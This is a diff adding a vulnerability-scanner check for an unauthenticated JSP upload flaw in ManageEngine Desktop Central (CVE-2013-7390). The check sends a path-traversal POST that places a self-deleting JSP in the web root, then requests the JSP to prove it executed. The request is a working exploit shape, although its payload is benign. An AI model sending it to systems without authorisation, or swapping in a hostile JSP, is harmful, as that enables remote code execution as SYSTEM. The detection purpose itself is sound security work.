@@ -1,0 +1,115 @@
+# ManageEngine Desktop Central < 8.0.0 build 80293 — unauthenticated arbitrary
+# file upload in AgentLogUploadServlet (/agentLogUploader), CVE-2013-7390;
+# CVE-2014-5007 tracks the same servlet's incomplete fix (traversal still
+# possible up to 9 build 90054 with a valid computerName/domainName/customerId).
+#
+# Ported from OpenVAS/Greenbone NVT
+#   2013/gb_manageengine_desktopcentral_file_upload_vuln.nasl
+#   (OID 1.3.6.1.4.1.25623.1.0.803777, GPL-2.0-only)
+# Exploit shape from the Security-Assessment.com advisory (EDB-29674) and the
+# Metasploit module exploits/windows/http/desktopcentral_file_upload.
+#
+# The servlet builds the output path from customerId / domainName /
+# computerName / filename without sanitising them or checking that the caller
+# is a registered agent. customerId=.. with domainName=webapps and
+# computerName=DesktopCentral lands the file in the web application root
+# (webapps\DesktopCentral), where a .jsp is compiled and run by Tomcat as SYSTEM.
+#
+# Detection (QoD 97, real exploitation, benign):
+#   1. POST a per-run JSP (random name) through the traversal. The JSP only
+#      prints NOCTIS<a+b>END — the sum of two per-run random numbers, so the
+#      digits never appear in the uploaded source — and then deletes its own
+#      file (application.getRealPath(servletPath).delete()).
+#   2. GET /<name>.jsp: only a server that wrote the file into the web root AND
+#      compiled/executed it returns the computed sum. A server serving the file
+#      as static text returns the source (no sum); a fixed server never writes
+#      it (404).
+#
+# Better than the NASL: the NASL only checks that the upload request answers
+# "200 + X-dc-header: yes" (a header every Desktop Central response carries)
+# and, with customerId=1, writes its file outside the web root, so it never
+# proves the file was written or executable. This feed proves execution and
+# leaves no file in the web root (the JSP removes itself when it runs; only
+# Tomcat's compiled copy stays in its work directory, as with any JSP).
+#
+# Limitation: builds 80293 – 90054 (CVE-2014-5007 only) need a valid
+# registered agent computerName/domainName/customerId, which an
+# unauthenticated scanner does not know; those builds are not reported.
+uid: 028368a5-77e2-4b14-93cd-e1c4fc6538ca
+name: "ManageEngine Desktop Central AgentLogUploadServlet Unauthenticated JSP Upload (CVE-2013-7390)"
+description: |
+  Detects ManageEngine Desktop Central builds before 8.0.0 build 80293 whose
+  /agentLogUploader servlet writes an uploaded file to a path built from
+  unsanitised request parameters without authentication, allowing a JSP to be
+  placed in the web root and executed as SYSTEM. The test uploads a per-run JSP
+  with customerId=.. (traversal into the web application root), then requests
+  it: the JSP prints the sum of two random numbers and deletes itself. The
+  finding is reported only when that computed sum comes back, which proves the
+  file was written and executed; a server that stores or echoes the file
+  without running it is not reported. Builds 80293 to 9 build 90054, which only
+  remain exploitable with a valid registered agent's computer, domain and
+  customer identifiers (CVE-2014-5007), are not reported.
+cves: [CVE-2013-7390, CVE-2014-5007]
+cvss: 9.8
+severity: critical
+category: rce
+confidence_base: 0.30
+tags: [manageengine, desktop-central, zoho, file-upload, jsp, rce, intrusive]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+references:
+  - "https://nvd.nist.gov/vuln/detail/CVE-2013-7390"
+  - "https://nvd.nist.gov/vuln/detail/CVE-2014-5007"
+  - "https://www.exploit-db.com/exploits/29674"
+  - "https://www.exploit-db.com/exploits/34518"
+  - "https://github.com/rapid7/metasploit-framework/blob/master/modules/exploits/windows/http/desktopcentral_file_upload.rb"
+
+steps:
+  # Per-run file name and two random operands; the marker is their sum, which
+  # is never present in the uploaded source.
+  - id: gen
+    action: script
+    code: |
+      let a = rand_int(100000, 999999);
+      let b = rand_int(100000, 999999);
+      #{ name: "noctis" + rand_hex(8), a: a, b: b, marker: "NOCTIS" + (a + b) + "END" }
+    store_as: g
+
+  # customerId=.. + domainName=webapps + computerName=DesktopCentral resolves to
+  # the web application root. The JSP prints the marker and removes itself.
+  - id: upload
+    action: http_request
+    method: POST
+    path: "/agentLogUploader?computerName=DesktopCentral&domainName=webapps&customerId=..&filename={{g.name}}.jsp"
+    port: "{{port}}"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 10
+    headers:
+      Content-Type: "text/html;"
+    body: "<% out.print(\"NOCTIS\" + ({{g.a}} + {{g.b}}) + \"END\"); try { new java.io.File(application.getRealPath(request.getServletPath())).delete(); } catch (Exception e) { } %>"
+    store_as: up
+
+  - id: fetch
+    action: http_request
+    method: GET
+    path: "/{{g.name}}.jsp"
+    port: "{{port}}"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 15
+    store_as: jsp
+
+  # Only a server that executed the uploaded JSP returns the computed sum.
+  - id: confirm
+    action: match
+    source: jsp.body
+    pattern: "NOCTIS[0-9]+END"
+    condition: "jsp.status == 200 && stridx(jsp.body, g.marker) >= 0"
+    on_match:
+      finding:
+        confidence_delta: 0.67
+        qod: 97
+        evidence: "Unauthenticated POST /agentLogUploader?computerName=DesktopCentral&domainName=webapps&customerId=..&filename={{g.name}}.jsp wrote a JSP into the web root; GET /{{g.name}}.jsp executed it and returned the computed marker {{g.marker}} (the JSP deleted itself after running)"
+      stop: true
